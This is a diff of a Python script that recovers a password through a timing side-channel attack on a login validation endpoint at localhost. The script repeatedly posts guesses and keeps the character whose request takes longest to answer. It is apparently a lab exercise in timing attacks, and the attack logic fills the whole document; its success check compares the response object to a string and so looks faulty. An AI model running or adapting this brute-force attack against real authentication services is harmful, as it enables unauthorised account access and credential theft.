@@ -4,30 +4,31 @@ import random
 
 URL = "http://127.0.0.1:5000/validate_password"
 
-reference_time = []
-for i in range(1,10):
-    time_start = time.time()
-    response = requests.post(URL, json={"user_input": ""})
-    time_end = time.time()
-    reference_time.append(time_end - time_start)
-
-mean_reference_time = sum(reference_time) / len(reference_time)
-print("Mean reference time: ", mean_reference_time)
 
 
-validated_char_number = 0
+char_time_index = []
+validated_chars = ""
+last_validated_char_number = 0
 brutforce_password = ""
-while True:
-    brutforce_password = "".join(list(brutforce_password)[:validated_char_number]) + random.choice('abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789!@#$%^&*()') + "".join(list(brutforce_password)[validated_char_number+1:])
+char_index = 0
+char_list = list('_abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789!@#$%^&*()')
 
-    time_start = time.time()
-    response = requests.post(URL, json={"user_input": brutforce_password})
-    time_end = time.time()
-    run_time = time_end - time_start
-    print("Run time: ", run_time)
-    validated_char_number = int(run_time / mean_reference_time)
-    if response == True:
+
+while True:
+    for char_index in range(0, len(char_list)):
+        brutforce_password = validated_chars + char_list[char_index]
+        time_start = time.perf_counter_ns()
+        response = requests.post(URL, json={"user_input": brutforce_password})
+        time_end = time.perf_counter_ns()
+        run_time = time_end - time_start
+        char_time_index.append(run_time)
+
+    selected_char_index = char_time_index.index(max(char_time_index))
+    validated_chars += char_list[selected_char_index]
+    char_index += 1
+    char_time_index = []
+    if response == "True":
         print("Password found: ", brutforce_password)
         break   
     else:
-        print("Found so far: ", list(brutforce_password)[:validated_char_number])
+        print("Found so far: ", validated_chars)
